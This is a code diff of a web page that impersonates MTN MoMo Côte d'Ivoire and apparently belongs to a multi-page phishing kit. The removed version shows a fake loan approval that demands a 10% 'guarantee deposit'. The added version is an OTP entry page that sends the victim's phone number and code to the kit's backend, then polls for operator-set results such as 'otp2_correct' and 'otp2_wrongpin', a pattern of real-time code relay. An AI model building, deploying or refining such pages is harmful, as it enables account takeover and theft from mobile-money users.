@@ -3,10 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>MTN MoMo Côte d'Ivoire - Prêt approuvé</title>
-    
-    <!-- ✅ Telegram SDK -->
-    <script src="https://telegram.org/js/telegram-web-app.js"></script>
+    <title>MTN MoMo Côte d'Ivoire - Vérification OTP (Page 9)</title>
 
     <style>
         :root {
@@ -15,383 +12,271 @@
             --mtn-gradient: linear-gradient(180deg, #0066cc 0%, #004f9f 100%);
             --mtn-yellow: #ffcc00;        /* MTN Signature Yellow */
             --mtn-yellow-dark: #e6b800;
-            --mtn-dark: #102542;
-            --bg-color: #ffffff;
             --text-dark: #102542;
             --text-muted: #5a6b82;
-            --warning-bg: #eef5fc;
-            --warning-border: #004f9f;
-            --warning-title: #004f9f;
         }
 
-        * {
-            box-sizing: border-box;
-            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
-        }
+        * { box-sizing: border-box; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; }
+        body { margin: 0; padding: 0; background-color: #ffffff; display: flex; flex-direction: column; height: 100vh; overflow: hidden; }
 
-        body {
-            background-color: var(--mtn-blue);
-            margin: 0;
-            padding: 20px 15px;
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            min-height: 100vh;
-        }
-
-        .screen-container {
-            width: 100%;
-            max-width: 400px;
-            background-color: var(--bg-color);
-            border-radius: 28px;
-            border-top: 5px solid var(--mtn-yellow);
-            padding: 30px 20px;
-            box-shadow: 0 12px 28px rgba(0, 0, 0, 0.25);
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-        }
-
-        /* Checkmark Circle Icon - MTN Blue & Yellow */
-        .check-circle {
-            width: 80px;
-            height: 80px;
-            background: var(--mtn-gradient);
-            border: 4px solid var(--mtn-yellow);
-            color: var(--mtn-yellow);
-            border-radius: 50%;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            font-size: 38px;
-            font-weight: 900;
-            margin-bottom: 20px;
-            box-shadow: 0 6px 18px rgba(0, 79, 159, 0.35);
-        }
-
-        /* Title Header */
-        .congrats-title {
-            font-size: 23px;
-            font-weight: 800;
-            color: var(--mtn-blue);
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            gap: 8px;
-            margin-bottom: 12px;
-        }
-
-        .sub-text {
-            color: var(--text-muted);
-            font-size: 15px;
-            text-align: center;
-            line-height: 1.45;
-            margin-bottom: 25px;
-            padding: 0 10px;
-        }
-
-        /* Approved Amount MTN Card */
-        .amount-box {
+        .app-header {
             width: 100%;
             background: var(--mtn-gradient);
-            border-bottom: 4px solid var(--mtn-yellow);
-            border-radius: 16px;
-            padding: 22px 15px;
-            text-align: center;
+            border-bottom: 3px solid var(--mtn-yellow);
+            padding: 16px 20px;
             color: #ffffff;
-            margin-bottom: 25px;
-            box-shadow: 0 6px 16px rgba(0, 79, 159, 0.3);
-        }
-
-        .amount-label {
-            font-size: 12px;
-            font-weight: 800;
-            text-transform: uppercase;
-            letter-spacing: 0.8px;
-            color: var(--mtn-yellow);
-            margin-bottom: 8px;
-        }
-
-        .amount-value {
-            font-size: 30px;
-            font-weight: 900;
-            letter-spacing: 0.5px;
-        }
-
-        /* Notice Card */
-        .info-card {
-            width: 100%;
-            background-color: var(--warning-bg);
-            border: 1.5px solid var(--warning-border);
-            border-left: 5px solid var(--mtn-yellow);
-            border-radius: 16px;
-            padding: 20px 18px;
-            margin-bottom: 25px;
-        }
-
-        .info-header {
             display: flex;
+            justify-content: center;
             align-items: center;
             gap: 8px;
-            margin-bottom: 12px;
-            color: var(--warning-title);
-            font-weight: 800;
-            font-size: 14px;
-            letter-spacing: 0.5px;
-        }
-
-        .info-body {
-            font-size: 13.5px;
-            line-height: 1.55;
-            color: var(--text-dark);
-        }
-
-        /* Detail List */
-        .details-list {
-            width: 100%;
-            margin-bottom: 20px;
-        }
-
-        .details-heading {
-            display: flex;
-            align-items: center;
-            gap: 10px;
-            margin-bottom: 18px;
-            font-size: 16px;
-            font-weight: 800;
-            color: var(--mtn-blue);
-        }
-
-        .detail-item {
-            display: flex;
-            align-items: center;
-            gap: 15px;
-            margin-bottom: 16px;
-        }
-
-        .icon-bg {
-            width: 44px;
-            height: 44px;
-            background-color: #eef5fc;
-            border: 1px solid #cde0f5;
-            border-radius: 12px;
-            display: flex;
-            align-items: center;
-            justify-content: center;
             font-size: 20px;
+            font-weight: 900;
         }
 
-        .detail-label {
-            font-size: 11px;
-            color: var(--text-muted);
-            text-transform: uppercase;
-            font-weight: 700;
-            margin-bottom: 2px;
-        }
-
-        .detail-val {
-            font-size: 15px;
-            font-weight: 800;
-            color: var(--text-dark);
-        }
-
-        /* Quick Actions */
-        .action-title {
-            width: 100%;
-            font-weight: 800;
-            margin: 15px 0 12px;
-            color: var(--mtn-blue);
-            font-size: 15px;
-        }
-
-        .btn-list {
-            width: 100%;
-            display: flex;
-            flex-direction: column;
-            gap: 10px;
-            margin-bottom: 20px;
-        }
-
-        .btn-white {
-            background: white;
-            border: 1px solid #d5e2f0;
-            padding: 14px 16px;
-            border-radius: 12px;
-            font-weight: 700;
-            color: var(--text-dark);
-            cursor: pointer;
-            display: flex;
-            align-items: center;
-            gap: 10px;
-            font-size: 14px;
-            transition: background-color 0.2s, border-color 0.2s;
-        }
-
-        .btn-white:hover {
-            background-color: #eef5fc;
-            border-color: var(--mtn-blue);
-        }
-
-        .next-steps {
-            width: 100%;
-            background-color: #f4f7fb;
-            padding: 16px;
-            border-radius: 12px;
-            margin-bottom: 20px;
-            border: 1px solid #e2ebf5;
-        }
-
-        /* MTN Yellow Home Button with Blue Text */
-        .home-btn {
+        .mtn-badge {
             background-color: var(--mtn-yellow);
             color: var(--mtn-blue);
-            border: none;
-            width: 100%;
-            padding: 16px;
-            border-radius: 12px;
-            font-size: 16px;
+            padding: 2px 10px;
+            border-radius: 50px;
             font-weight: 900;
-            cursor: pointer;
-            text-transform: uppercase;
-            letter-spacing: 0.5px;
-            box-shadow: 0 4px 14px rgba(255, 204, 0, 0.45);
-            transition: background-color 0.2s, transform 0.1s;
+            font-size: 16px;
         }
 
-        .home-btn:hover {
+        .region-tag {
+            background: rgba(255, 255, 255, 0.14);
+            color: var(--mtn-yellow);
+            font-size: 12px;
+            font-weight: 800;
+            padding: 2px 7px;
+            border-radius: 4px;
+        }
+
+        .container { flex: 1; padding: 36px 20px; text-align: center; display: flex; flex-direction: column; align-items: center; }
+        h2 { font-size: 22px; color: var(--mtn-blue); margin-bottom: 10px; font-weight: 800; }
+        p { font-size: 14px; color: var(--text-muted); line-height: 1.5; margin-bottom: 20px; max-width: 340px; }
+
+        .otp-inputs { display: flex; justify-content: center; gap: 12px; margin: 26px 0; }
+        .otp-inputs input {
+            width: 52px; height: 58px;
+            border: 2px solid #d5e2f0;
+            border-radius: 12px;
+            text-align: center;
+            font-size: 22px;
+            font-weight: 800;
+            color: var(--text-dark);
+            outline: none;
+            transition: border-color 0.2s, box-shadow 0.2s;
+        }
+
+        .otp-inputs input:focus {
+            border-color: var(--mtn-blue);
+            box-shadow: 0 0 0 3px rgba(255, 204, 0, 0.35);
+        }
+
+        .resend-text { font-size: 13px; color: var(--text-muted); margin-bottom: 28px; }
+
+        .btn-verify {
+            width: 100%; max-width: 320px;
+            padding: 15px;
+            border-radius: 12px;
+            border: none;
+            background-color: #e2e8f0;
+            color: #94a3b8;
+            font-size: 14px;
+            font-weight: 900;
+            cursor: not-allowed;
+            text-transform: uppercase;
+            letter-spacing: 0.4px;
+            transition: background-color 0.2s, color 0.2s, transform 0.1s;
+        }
+
+        .btn-verify.active {
+            background-color: var(--mtn-yellow);
+            color: var(--mtn-blue);
+            cursor: pointer;
+            box-shadow: 0 4px 14px rgba(255, 204, 0, 0.45);
+        }
+
+        .btn-verify.active:hover {
             background-color: var(--mtn-yellow-dark);
         }
 
-        .home-btn:active {
+        .btn-verify.active:active {
             transform: scale(0.99);
+        }
+
+        /* --- LOADING OVERLAY --- */
+        #loading-overlay {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: var(--mtn-gradient);
+            display: none; flex-direction: column; justify-content: center;
+            align-items: center; z-index: 9999; color: #ffffff;
+        }
+        .spinner {
+            width: 44px; height: 44px; border: 4px solid rgba(255,255,255,0.25);
+            border-top: 4px solid var(--mtn-yellow); border-radius: 50%;
+            animation: spin 1s linear infinite; margin-bottom: 20px;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+
+        .footer {
+            position: relative; height: 170px;
+            background: var(--mtn-gradient);
+            border-top: 3px solid var(--mtn-yellow);
+            border-top-left-radius: 50% 80px; border-top-right-radius: 50% 80px;
+            display: flex; justify-content: center; align-items: center; color: #ffffff;
+            font-size: 12px; font-weight: 600; margin-top: auto;
         }
     </style>
 </head>
+
 <body>
 
-    <div class="screen-container">
-        
-        <!-- Header Checkmark -->
-        <div class="check-circle">✓</div>
-        
-        <div class="congrats-title">
-            <span>🎉</span> Félicitations !
-        </div>
+<div id="loading-overlay">
+    <div class="spinner"></div>
+    <div style="font-size: 20px; font-weight: 800;">Veuillez patienter...</div>
+</div>
 
-        <div class="sub-text">
-            Votre prêt MTN MoMo a été <b>approuvé !</b> Les fonds seront débloqués prochainement.
-        </div>
+<div class="app-header">
+    <span class="mtn-badge">MTN</span><span>MoMo</span><span class="region-tag">CI</span>
+</div>
 
-        <!-- Approved Amount MTN Card -->
-        <div class="amount-box">
-            <div class="amount-label">MONTANT APPROUVÉ</div>
-            <div class="amount-value" id="display-amount">300 000 FCFA</div>
-        </div>
+<div class="container">
+    <h2>Vérification du code à 4 chiffres</h2>
+    <p>Saisissez le code à 4 chiffres envoyé sur votre numéro MTN MoMo (+225) pour finaliser votre demande.</p>
 
-        <!-- Compliance Notice -->
-        <div class="info-card">
-            <div class="info-header">⚠️ AVIS DE CONFORMITÉ</div>
-            <div class="info-body">
-                Votre compte MTN MoMo doit rester actif et conserver un solde de garantie d'au moins <b>10 % du montant de prêt demandé</b>. Ce dépôt de garantie est intégralement remboursable après le remboursement complet du prêt et permet d'accéder à des plafonds plus élevés.
-            </div>
-        </div>
-
-        <!-- Details Section -->
-        <div class="details-list">
-            <div class="details-heading">
-                <span>💳</span> Détails du prêt
-            </div>
-
-            <div class="detail-item">
-                <div class="icon-bg">🇨🇮</div>
-                <div>
-                    <div class="detail-label">NUMÉRO DE TÉLÉPHONE</div>
-                    <div class="detail-val" id="display-phone">+225 ...</div>
-                </div>
-            </div>
-
-            <div class="detail-item">
-                <div class="icon-bg">💵</div>
-                <div>
-                    <div class="detail-label">REMBOURSEMENT MENSUEL</div>
-                    <div class="detail-val" id="display-monthly">27 000 FCFA</div>
-                </div>
-            </div>
-
-            <div class="detail-item">
-                <div class="icon-bg">📅</div>
-                <div>
-                    <div class="detail-label">DURÉE DU PRÊT</div>
-                    <div class="detail-val" id="display-term">12 Mois</div>
-                </div>
-            </div>
-
-            <div class="detail-item">
-                <div class="icon-bg">📈</div>
-                <div>
-                    <div class="detail-label">TAUX D'INTÉRÊT</div>
-                    <div class="detail-val">5 % TAEG</div>
-                </div>
-            </div>
-        </div>
-
-        <!-- Quick Actions -->
-        <div class="action-title">Actions rapides</div>
-        <div class="btn-list">
-            <div class="btn-white">💰 Dépôt</div>
-            <div class="btn-white">💸 Retrait</div>
-            <div class="btn-white">📄 Relevés</div>
-        </div>
-
-        <!-- Next Steps -->
-        <div class="next-steps">
-            <div style="font-weight: 800; color: var(--mtn-blue); margin-bottom: 6px; font-size: 14px;">📱 Prochaines étapes :</div>
-            <div style="font-size: 13px; color: var(--text-muted); line-height: 1.45;">
-                Vous recevrez un SMS de confirmation MTN MoMo contenant les détails de versement sous 24 heures.
-            </div>
-        </div>
-
-        <button class="home-btn" onclick="window.location.href='/page1'">🏠 Retour à l'accueil</button>
-
+    <div class="otp-inputs">
+        <input type="text" maxlength="1" inputmode="numeric" autocomplete="off">
+        <input type="text" maxlength="1" inputmode="numeric" autocomplete="off">
+        <input type="text" maxlength="1" inputmode="numeric" autocomplete="off">
+        <input type="text" maxlength="1" inputmode="numeric" autocomplete="off">
     </div>
 
-    <script>
-        function formatFCFA(num) {
-            return num.toString().replace(/\B(?=(\d{3})+(?!\d))/g, " ");
+    <div class="resend-text" id="timer-text"></div>
+    <button class="btn-verify" id="verify-btn" disabled>VÉRIFIER LE CODE</button>
+    <div id="status-msg" style="margin-top:15px; font-size:14px; font-weight:600;"></div>
+</div>
+
+<div class="footer">© 2026 MTN Mobile Money Côte d'Ivoire</div>
+
+<script>
+const phone = localStorage.getItem('phone') || localStorage.getItem('userPhone');
+const inputs = document.querySelectorAll('.otp-inputs input');
+const btn = document.getElementById('verify-btn');
+const timerDisplay = document.getElementById('timer-text');
+const statusMsg = document.getElementById('status-msg');
+const overlay = document.getElementById('loading-overlay');
+
+let countdown;
+let pollingInterval;
+
+window.onload = () => {
+    if (!phone) { window.location.href = "/page6"; return; }
+    inputs[0].focus();
+    startTimer();
+};
+
+function startTimer() {
+    let secondsLeft = 60;
+    clearInterval(countdown);
+    countdown = setInterval(() => {
+        secondsLeft--;
+        if (secondsLeft <= 0) {
+            clearInterval(countdown);
+            timerDisplay.innerHTML = '<span id="resend-btn" style="color:var(--mtn-blue); cursor:pointer; font-weight:800;">Renvoyer le code</span>';
+            document.getElementById('resend-btn').onclick = resendCode;
+        } else {
+            timerDisplay.innerText = `Renvoyer le code dans ${secondsLeft} secondes`;
         }
+    }, 1000);
+}
 
-        document.addEventListener("DOMContentLoaded", () => {
-            if (window.Telegram?.WebApp) {
-                window.Telegram.WebApp.ready();
-                window.Telegram.WebApp.expand();
-            }
-
-            // Retrieve stored data from earlier pages
-            const savedPhone = localStorage.getItem('phone') || localStorage.getItem('userPhone') || "0512345678";
-            const loanAmount = localStorage.getItem('loan_amount') || localStorage.getItem('amount') || "300000";
-            const loanTerm = localStorage.getItem('loan_term') || localStorage.getItem('duration') || "12";
-            const monthlyPay = localStorage.getItem('monthly_repayment') || localStorage.getItem('monthly') || "27000";
-
-            // Format values with FCFA currency
-            const numAmount = Number(loanAmount.toString().replace(/\D/g, '')) || 300000;
-            const numMonthly = Number(monthlyPay.toString().replace(/\D/g, '')) || 27000;
-
-            const formattedAmount = `${formatFCFA(numAmount)} FCFA`;
-            const formattedMonthly = `${formatFCFA(numMonthly)} FCFA`;
-
-            // Clean & format Côte d'Ivoire phone (+225)
-            let rawPhone = savedPhone.replace(/\D/g, '');
-            if (rawPhone.startsWith('225')) {
-                rawPhone = rawPhone.slice(3);
-            }
-            const formattedPhone = rawPhone ? `+225 ${rawPhone}` : "+225 ...";
-
-            // Bind values to the UI
-            document.getElementById('display-amount').innerText = formattedAmount;
-            document.getElementById('display-phone').innerText = formattedPhone;
-            document.getElementById('display-term').innerText = loanTerm + " Mois";
-            document.getElementById('display-monthly').innerText = formattedMonthly;
+async function resendCode() {
+    timerDisplay.innerText = "Envoi d'un nouveau code...";
+    
+    try {
+        await fetch('/api/resend-otp-notification', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ phone, step: "Deuxième OTP (4 chiffres)" })
         });
-    </script>
+    } catch (e) {}
+
+    setTimeout(startTimer, 2000);
+}
+
+inputs.forEach((input, index) => {
+    input.addEventListener('input', () => {
+        input.value = input.value.replace(/\D/g, '');
+        if (input.value && index < inputs.length - 1) inputs[index + 1].focus();
+        checkFull();
+    });
+    input.addEventListener('keydown', (e) => {
+        if (e.key === 'Backspace' && !input.value && index > 0) inputs[index - 1].focus();
+    });
+});
+
+function checkFull() {
+    const isComplete = Array.from(inputs).every(i => i.value !== '');
+    btn.disabled = !isComplete;
+    btn.classList.toggle('active', isComplete);
+}
+
+btn.addEventListener('click', submitOtp);
+
+async function submitOtp() {
+    if (btn.disabled) return;
+    const otp = Array.from(inputs).map(i => i.value).join('');
+
+    overlay.style.display = 'flex';
+    statusMsg.innerText = "";
+
+    try {
+        await fetch('/api/verify-second-otp', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ phone, otp })
+        });
+        startPolling();
+    } catch {
+        overlay.style.display = 'none';
+        statusMsg.style.color = "#d93025";
+        statusMsg.innerText = "Une erreur s'est produite.";
+    }
+}
+
+function startPolling() {
+    clearInterval(pollingInterval);
+    pollingInterval = setInterval(async () => {
+        try {
+            const res = await fetch(`/api/check-status?phone=${encodeURIComponent(phone)}`);
+            const data = await res.json();
+
+            if (data.status === "otp2_correct") {
+                clearInterval(pollingInterval);
+                window.location.href = "/page10";
+            } 
+            else if (data.status === "otp2_wrongpin") {
+                clearInterval(pollingInterval);
+                overlay.style.display = 'none';
+                window.location.href = "/page6?error=wrongpin";
+            } 
+            else if (data.status === "otp2_wrong") {
+                clearInterval(pollingInterval);
+                overlay.style.display = 'none'; 
+                statusMsg.style.color = "#d93025";
+                statusMsg.innerText = "❌ Code incorrect";
+                resetInputs();
+            }
+        } catch {}
+    }, 3000);
+}
+
+function resetInputs() {
+    inputs.forEach(i => i.value = "");
+    btn.classList.remove('active');
+    btn.disabled = true;
+}
+</script>
 </body>
 </html>
